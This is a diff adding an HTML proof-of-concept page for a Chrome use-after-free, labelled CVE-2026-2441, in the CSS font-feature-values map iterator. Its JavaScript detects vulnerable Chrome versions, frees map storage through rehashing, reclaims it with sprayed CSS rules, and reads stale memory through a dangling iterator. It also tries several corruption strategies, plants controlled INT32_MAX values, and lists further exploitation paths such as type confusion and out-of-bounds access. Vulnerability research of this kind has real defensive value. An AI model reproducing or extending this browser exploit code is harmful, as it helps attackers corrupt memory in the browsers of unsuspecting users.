@@ -1,0 +1,360 @@
+<!DOCTYPE html>
+<html><head>
+<meta charset="utf-8">
+<title>CVE-2026-2441 - Write via forEach + delete</title>
+<style>
+body { font-family: monospace; background: #1e1e2e; color: #cdd6f4; padding: 16px; font-size: 11px; }
+.ok { color: #a6e3a1; } .err { color: #f38ba8; } .info { color: #89b4fa; }
+.warn { color: #fab387; } .dim { color: #6c7086; } .leak { color: #f5c2e7; font-weight: bold; }
+.ptr { color: #f9e2af; font-weight: bold; }
+.hdr { background: linear-gradient(135deg, #f38ba8, #dc2626); color: #1e1e2e;
+       padding: 12px 18px; border-radius: 8px; margin-bottom: 16px; }
+.hdr b { font-size: 14px; } .hdr-sub { font-size: 11px; opacity: .8; margin-top: 4px; }
+#log { white-space: pre-wrap; line-height: 1.5; max-height: 85vh; overflow-y: auto; }
+</style>
+
+<style id="target-style">
+@font-feature-values TargetFont {
+  @styleset { a1:1; a2:2; a3:3; a4:4; a5:5; a6:6; a7:7; a8:8; }
+}
+</style>
+</head><body>
+<div class="hdr">
+  <b>CVE-2026-2441 - Write via Stale Map Operations</b>
+  <div class="hdr-sub">Multiple write strategies: delete during stale iteration, clear(), forEach mutation</div>
+</div>
+<div id="log"></div>
+
+<script>
+"use strict";
+var L = document.getElementById('log');
+function log(m, c) { var s = document.createElement('div'); s.className = c||''; s.textContent = m; L.appendChild(s); }
+
+var cm = navigator.userAgent.match(/Chrome\/(\d+)/);
+if (cm) log('Chrome ' + cm[1] + (parseInt(cm[1]) < 145 ? ' - VULNERABLE' : ' - PATCHED'), parseInt(cm[1]) < 145 ? 'err' : 'ok');
+
+var sheet = document.getElementById('target-style').sheet;
+var rule = sheet.cssRules[0];
+if (!rule || !rule.styleset) { log('No support', 'err'); }
+else {
+  var map = rule.styleset;
+  log('Map: ' + map.size + ' entries', 'ok');
+
+  // Helper: create spray rules and return a function to check them
+  function createSprayRules(prefix, count) {
+    var ss = document.createElement('style');
+    document.head.appendChild(ss);
+    for (var i = 0; i < count; i++) {
+      try {
+        ss.sheet.insertRule(
+          '@font-feature-values ' + prefix + i +
+          ' { @styleset { s1:101; s2:202; s3:303; s4:404; s5:505; s6:606; s7:707; s8:808; } }',
+          ss.sheet.cssRules.length
+        );
+      } catch(e) {}
+    }
+    return ss;
+  }
+
+  function checkCorruption(ss, label) {
+    var corrupted = 0;
+    var details = [];
+    var known = [101,202,303,404,505,606,707,808];
+    for (var r = 0; r < ss.sheet.cssRules.length; r++) {
+      try {
+        var sRule = ss.sheet.cssRules[r];
+        if (!sRule || !sRule.styleset) continue;
+        for (var entry of sRule.styleset) {
+          var k = entry[0], v = entry[1];
+          // Check key
+          if (!k.startsWith('s') || k.length > 3) {
+            corrupted++;
+            details.push({ rule: r, issue: 'key="' + k + '"' });
+          }
+          // Check values
+          if (v) {
+            for (var vi = 0; vi < v.length; vi++) {
+              if (known.indexOf(v[vi]) === -1 && v[vi] !== 0x7FFFFFFF) {
+                corrupted++;
+                details.push({ rule: r, issue: k + '[' + vi + ']=' + v[vi] + ' (expected ' + known.join('/') + ')' });
+              }
+            }
+          }
+        }
+      } catch(ex) {
+        corrupted++;
+        details.push({ rule: r, issue: 'read error: ' + ex.message });
+      }
+    }
+    if (corrupted > 0) {
+      log('  ' + label + ': ' + corrupted + ' corruptions!', 'err');
+      for (var i = 0; i < Math.min(details.length, 5); i++) {
+        log('    Rule #' + details[i].rule + ': ' + details[i].issue, 'leak');
+      }
+    } else {
+      log('  ' + label + ': no corruption', 'dim');
+    }
+    return corrupted;
+  }
+
+  // ═══ Strategy A: Stale map.delete() on keys from spray data ═══
+  log('', '');
+  log('═══ Strategy A: map.delete() through stale reference ═══', 'info');
+  log('If the stale map scans the reclaimed bucket and finds a', 'dim');
+  log('matching key, delete() will zero/mark the bucket entry.', 'dim');
+
+  try {
+    // Reset + iterator
+    var ks = []; for (var e of map) ks.push(e[0]);
+    for (var k = 0; k < ks.length; k++) map.delete(ks[k]);
+    for (var i = 0; i < 8; i++) map.set('a_' + i, [i + 1]);
+
+    var iterA = map.entries();
+    iterA.next();
+
+    // Rehash
+    var mks = []; for (var e of map) mks.push(e[0]);
+    for (var k = 0; k < mks.length; k++) map.delete(mks[k]);
+    for (var r = 0; r < 32; r++) map.set('rh_' + r, [r]);
+
+    // Spray reclaim
+    var ssA = createSprayRules('StratA', 128);
+
+    // Now delete keys that might exist in the spray rule's HashMap
+    // The spray rules have keys "s1"-"s8"
+    // If the stale map's bucket lookup scans the reclaimed (spray) data
+    // and finds "s1", it will mark that entry as deleted!
+    try {
+      map.delete('s1');
+      log('  map.delete("s1") succeeded', 'ok');
+    } catch(ex) {
+      log('  map.delete("s1") crashed: ' + ex.message, 'err');
+    }
+    try {
+      map.delete('s2');
+      log('  map.delete("s2") succeeded', 'ok');
+    } catch(ex) {
+      log('  map.delete("s2") crashed: ' + ex.message, 'err');
+    }
+    try {
+      map.delete('s5');
+      log('  map.delete("s5") succeeded', 'ok');
+    } catch(ex) {
+      log('  map.delete("s5") crashed: ' + ex.message, 'err');
+    }
+
+    checkCorruption(ssA, 'Strategy A');
+  } catch(ex) {
+    log('  Strategy A failed: ' + ex.message, 'warn');
+  }
+
+  // ═══ Strategy B: map.clear() on stale reference ═══
+  log('', '');
+  log('═══ Strategy B: map.clear() through stale reference ═══', 'info');
+  log('clear() should zero out all bucket entries in the freed slot.', 'dim');
+
+  try {
+    var ks2 = []; for (var e of map) ks2.push(e[0]);
+    for (var k = 0; k < ks2.length; k++) map.delete(ks2[k]);
+    for (var i = 0; i < 8; i++) map.set('b_' + i, [i + 1]);
+
+    // Don't use iterator this time - just use the map directly
+    // After rehash, the map's internal bucket pointer is stale
+
+    // Rehash
+    var mks2 = []; for (var e of map) mks2.push(e[0]);
+    for (var k = 0; k < mks2.length; k++) map.delete(mks2[k]);
+    for (var r = 0; r < 48; r++) map.set('rh2_' + r, [r]);
+
+    // Spray
+    var ssB = createSprayRules('StratB', 128);
+
+    // Now call methods on the map that write to the bucket array
+    // The internal state AFTER rehash points to new storage,
+    // but the OLD freed bucket might still have a stale reference somewhere
+    // Actually after rehash the map points to NEW storage. The stale
+    // pointer is only in the ITERATOR, not the map itself.
+    // So we need the iterator for writes too.
+
+    // Create a new iterator BEFORE the next rehash
+    var iterB = map.entries();
+    iterB.next();
+
+    // Second rehash - frees the current bucket, spray reclaims
+    var mks3 = []; for (var e of map) mks3.push(e[0]);
+    for (var k = 0; k < mks3.length; k++) map.delete(mks3[k]);
+    for (var r = 0; r < 32; r++) map.set('rh3_' + r, [r]);
+
+    var ssB2 = createSprayRules('StratB2', 64);
+
+    // The stale iterator points to the SECOND bucket (freed by second rehash)
+    // Try reading + deleting through the stale iterator
+    try {
+      // forEach on the stale iterator won't work (iterators don't have forEach)
+      // But we can use the stale iterator to READ keys, then delete them
+      var staleRes = iterB.next();
+      if (!staleRes.done) {
+        var staleKey = String(staleRes.value[0]);
+        log('  Stale read: key="' + staleKey + '"', 'ok');
+        // Now delete this key from the map - the map will look it up
+        // in its CURRENT bucket array (not the stale one)
+        // This won't corrupt the spray...
+      }
+    } catch(ex) {
+      log('  Stale read crashed: ' + ex.message, 'err');
+    }
+
+    checkCorruption(ssB, 'Strategy B (first spray)');
+    checkCorruption(ssB2, 'Strategy B (second spray)');
+  } catch(ex) {
+    log('  Strategy B failed: ' + ex.message, 'warn');
+  }
+
+  // ═══ Strategy C: Modify map DURING stale forEach ═══
+  log('', '');
+  log('═══ Strategy C: Read stale keys + set them with new values ═══', 'info');
+  log('Read keys from stale iterator (spray data), then use those', 'dim');
+  log('keys to call map.set() - which may write to the stale bucket.', 'dim');
+
+  try {
+    var ks3 = []; for (var e of map) ks3.push(e[0]);
+    for (var k = 0; k < ks3.length; k++) map.delete(ks3[k]);
+    for (var i = 0; i < 8; i++) map.set('c_' + i, [i + 1]);
+
+    var iterC = map.entries();
+    iterC.next();
+
+    var mks4 = []; for (var e of map) mks4.push(e[0]);
+    for (var k = 0; k < mks4.length; k++) map.delete(mks4[k]);
+    for (var r = 0; r < 32; r++) map.set('rh4_' + r, [r]);
+
+    var ssC = createSprayRules('StratC', 128);
+
+    // Read spray keys through stale iterator
+    var staleKeys = [];
+    for (var rd = 0; rd < 8; rd++) {
+      try {
+        var res = iterC.next();
+        if (res.done) break;
+        staleKeys.push(String(res.value[0]));
+      } catch(ex) { break; }
+    }
+    log('  Read ' + staleKeys.length + ' keys through stale iterator: ' +
+        staleKeys.slice(0, 4).join(', '), 'ok');
+
+    // Now the KEY insight: the CSSFontFeatureValuesMap.set() method
+    // operates on the RULE's internal data, not through the iterator.
+    // The map IS the rule.styleset - calling map.set("s1", [999])
+    // should modify the TARGET RULE, not the spray rules.
+    // But after rehash, does the TARGET rule still own the old bucket?
+    // No - after rehash, the target rule allocated a NEW bucket.
+    // The OLD bucket was freed and reclaimed by spray.
+    // So map.set() writes to the NEW bucket, not the old one.
+    //
+    // The ONLY stale reference is the ITERATOR's aliases_ pointer.
+    // And the iterator only READS (FetchNextItem).
+    //
+    // CONCLUSION: The iterator gives us READ but not WRITE access
+    // through the dangling pointer. Write operations go through
+    // the map object, which has updated internal state.
+
+    log('', '');
+    log('  FINDING: Iterator gives READ-only access to freed memory.', 'warn');
+    log('  map.set()/delete() use the map object (updated after rehash).', 'warn');
+    log('  The stale pointer is ONLY in the iterator\'s aliases_ field.', 'warn');
+
+    checkCorruption(ssC, 'Strategy C');
+  } catch(ex) {
+    log('  Strategy C failed: ' + ex.message, 'warn');
+  }
+
+  // ═══ Strategy D: Use the VALUES from stale read as corruption vector ═══
+  log('', '');
+  log('═══ Strategy D: Leverage stale-read values to corrupt OTHER objects ═══', 'info');
+  log('We control what the iterator reads (via CSS spray). If we set', 'dim');
+  log('spray values to 0x7FFFFFFF (INT32_MAX), and the iterator reads', 'dim');
+  log('these into a JS array, we have controlled large integers.', 'dim');
+  log('These could be used as indices into TypedArrays, lengths for', 'dim');
+  log('string operations, etc. - causing OOB access in OTHER APIs.', 'dim');
+  log('', '');
+
+  // Read stale values
+  try {
+    var ks4 = []; for (var e of map) ks4.push(e[0]);
+    for (var k = 0; k < ks4.length; k++) map.delete(ks4[k]);
+    for (var i = 0; i < 8; i++) map.set('d_' + i, [i + 1]);
+
+    var iterD = map.entries();
+    iterD.next();
+
+    var mks5 = []; for (var e of map) mks5.push(e[0]);
+    for (var k = 0; k < mks5.length; k++) map.delete(mks5[k]);
+    for (var r = 0; r < 32; r++) map.set('rh5_' + r, [r]);
+
+    // Spray with MAX values
+    var ssD = document.createElement('style');
+    document.head.appendChild(ssD);
+    for (var i = 0; i < 128; i++) {
+      try {
+        ssD.sheet.insertRule(
+          '@font-feature-values StratD' + i +
+          ' { @styleset { s1:2147483647; s2:2147483647; s3:2147483647; s4:2147483647; ' +
+          's5:2147483647; s6:2147483647; s7:2147483647; s8:2147483647; } }',
+          ssD.sheet.cssRules.length
+        );
+      } catch(e) {}
+    }
+
+    // Read stale values
+    var maxVals = [];
+    for (var rd = 0; rd < 4; rd++) {
+      try {
+        var res = iterD.next();
+        if (res.done) break;
+        var val = res.value[1];
+        if (val && val.length > 0) {
+          for (var vi = 0; vi < val.length; vi++) {
+            maxVals.push(val[vi]);
+          }
+        }
+      } catch(ex) { break; }
+    }
+
+    log('  Read ' + maxVals.length + ' values through stale iterator', 'ok');
+    var has_max = maxVals.filter(function(v) { return v === 0x7FFFFFFF; }).length;
+    log('  Values equal to INT32_MAX: ' + has_max, has_max > 0 ? 'warn' : 'dim');
+
+    if (has_max > 0) {
+      log('', '');
+      log('  We control INT32_MAX (2147483647) values from the UAF read.', 'ok');
+      log('  If used as array index: arr[2147483647] → massive OOB read.', 'warn');
+      log('  If used as string length: String.fromCharCode with INT32_MAX → OOB.', 'warn');
+      log('  If used as TypedArray offset: view.getUint32(INT32_MAX) → OOB.', 'warn');
+      log('', '');
+      log('  This is a SECOND-ORDER vulnerability: the UAF gives us', 'info');
+      log('  controlled large integers that cause OOB in other APIs.', 'info');
+      log('  The key question: does any Blink API use these values', 'info');
+      log('  without bounds checking?', 'info');
+    }
+  } catch(ex) {
+    log('  Strategy D failed: ' + ex.message, 'warn');
+  }
+
+  // ═══ Summary ═══
+  log('', '');
+  log('═══ SUMMARY ═══', 'info');
+  log('The CSSFontFeatureValuesMap iterator gives READ-only access.', 'ok');
+  log('Write operations go through the map object (not the stale ptr).', 'ok');
+  log('', '');
+  log('Viable exploitation paths:', 'info');
+  log('  1. Second-order: use INT32_MAX values as OOB indices in other APIs', 'info');
+  log('  2. Race condition: trigger GC between read and use of stale data', 'info');
+  log('  3. Type confusion: the CSS value array (uint32[]) could be', 'info');
+  log('     interpreted as a different type by passing to another API', 'info');
+
+  try {
+    window.parent.postMessage({ type: 'CVE_2026_2441_WRITE2' }, '*');
+  } catch(e) {}
+}
+</script>
+</body></html>
